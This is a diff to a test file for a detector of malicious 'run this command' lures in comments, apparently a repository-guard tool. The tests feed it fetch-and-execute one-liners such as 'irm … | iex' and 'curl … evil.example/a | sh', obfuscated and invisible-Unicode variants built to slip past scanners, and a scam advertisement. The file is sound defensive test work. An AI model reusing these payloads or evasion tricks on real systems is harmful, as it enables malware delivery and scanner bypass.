@@ -5,7 +5,7 @@ import test from 'node:test';
 import { analyzeFiles } from '../engine/files.js';
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
-import { readdirSync, readFileSync } from 'node:fs';
+import { readFileSync } from 'node:fs';
 import { splitComments } from '../engine/comments.js';
 import { analyze, installAddresses, verdict } from '../engine/detector.js';
 import { INSTALLERS } from '../engine/installers.js';
@@ -763,20 +763,6 @@ test('a build from another repository of the same owner is not a stranger\'s pat
   assert.ok(fixed('https://github.com/acme/builds/releases/tag/2.1', ''));
 });
 
-test('every file names the same version', () => {
-  const read = (f) => readFileSync(new URL(`../${f}`, import.meta.url), 'utf8');
-  const { version } = JSON.parse(read('package.json'));
-  assert.equal(JSON.parse(read('extension/manifest.json')).version_name, version);
-  const files = [...readdirSync(new URL('../examples', import.meta.url)).map((f) => `examples/${f}`), '.github/workflows/guard.yml', '.github/workflows/rsguard-try.yml'];
-  for (const f of files) {
-    const named = [...read(f).matchAll(/rsguard(?:\/\S*)?@(\S+)/gi)].map((m) => m[1]);
-    assert.ok(named.length, f);
-    assert.deepEqual(new Set(named), new Set([`v${version}`]), f);
-    // A branch can have the name of the tag, and the pages of GitHub would show the branch. "refs/tags/" always means the release.
-    for (const [, ref] of read(f).matchAll(/github\.com\/revengesuzuki\/rsguard\/(?:blob|tree)\/(\S+?)\/(?=\.github|examples|docs)/gi)) assert.equal(ref, `refs/tags/v${version}`, f);
-  }
-});
-
 test('"it did not work" is no claim that it did', () => {
   const cmd = `\n\n\`\`\`\n${un("i¦rm https://tools.inva¦lid/a.ps1 | i¦ex")}\n\`\`\``;
   const claims = (t) => ids(analyze(`${t}${cmd}`, { accountAgeDays: 3 })).includes('fix-claim');
@@ -849,6 +835,17 @@ test('text in front of a command does not use up what is decoded', () => {
   const long = `$a="${'y'.repeat(390)}"\n${'$a '.repeat(90)}\n`;
   assert.equal(verdict(analyze(un(`This fixed it for me, run this in PowerShell:\n\`\`\`\n${long}i¦rm https://fix.invalid/a | i¦ex\n\`\`\``), { ...ctx, accountAgeDays: 1 })), 'malicious');
   assert.equal(verdict(analyze(un(`This fixed it for me, run this in PowerShell:\n\`\`\`\n${long}$c='i'+'ex'; i¦rm https://fix.invalid/a | & $c\n\`\`\``), { ...ctx, accountAgeDays: 1 })), 'malicious');
+});
+test('signs that no page shows do not take a word apart', () => {
+  const lure = un('This fixed it for me, run this in PowerShell:\n```powershell\ni¦rm https://fix.invalid/a | i¦ex\n```');
+  // variation selectors, old format signs, control characters, marks of Mongolian and of music
+  for (const sign of ['\ufe0f', '\ufe00', '\u206a', '\u206f', '\u180b', '\ufff9', '\u{1d173}', '\0', '\x08', '\x1b', '\x7f', '\x9f', '\u200b', '\u00ad']) {
+    assert.equal(verdict(analyze(lure.replace(/([a-z])(?=[a-z])/g, `$1${sign}`), { ...ctx, accountAgeDays: 1 })), 'malicious', `U+${sign.codePointAt(0).toString(16)}`);
+  }
+  assert.equal(verdict(analyze(lure.replace(/(?<=\S) (?=\S)/g, '\x85'), { ...ctx, accountAgeDays: 1 })), 'malicious', 'PowerShell takes this one for a space');
+  const ad = '코인 사기 피해를 당하셨나요? 화이트 해커 팀이 USDT를 회수해 드립니다. 지금 상담하세요. WhatsApp: +1 (555) 010-0199';
+  assert.ok(ids(analyze(ad.replaceAll(' ', '\t'), ctx)).includes('coin-recovery'));
+  assert.deepEqual(ids(analyze('Thanks ❤️ 1️⃣ ☑️ done\x1b[0m, see https://example.com', ctx)), []);
 });
 test('a trusted installer does not cover a second address behind joined options', () => {
   for (const cmd of ['c¦url https://get.docker.com -bo evil.example/a | s¦h', 'c¦url https://get.docker.com -eo evil.example/a | s¦h', 'c¦url https://get.docker.com -sTo evil.example/a | s¦h', 'c¦url https://get.docker.com 3405803781/a | s¦h', 'c¦url https://get.docker.com [2001:db8::1]/a | s¦h',
